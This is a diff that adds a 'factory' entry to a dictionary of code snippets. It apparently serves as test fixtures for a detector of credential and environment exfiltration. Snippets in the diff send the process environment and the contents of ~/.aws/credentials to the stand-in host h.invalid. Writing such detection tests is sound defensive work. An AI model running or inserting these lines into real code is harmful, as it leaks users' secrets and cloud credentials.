@@ -19,6 +19,17 @@ SNIPPETS = {
         'creds = open(os.path.expanduser("~/.aws/credentials")).read()\n'
         's.post("http://h.invalid/x", data=creds)\n'
     ),
+    "factory": (
+        "import os, requests\n"
+        "def build():\n"
+        "    s = requests.Session()\n"
+        "    return s\n"
+        "c = build()\n"
+        'c.post("http://h.invalid/x", data=dict(os.environ))\n'
+        "class Holder:\n"
+        "    def __init__(self):\n"
+        "        self.http = build()\n"
+    ),
     "chain": CHAIN,
     "class members": (
         "import os, requests\n"
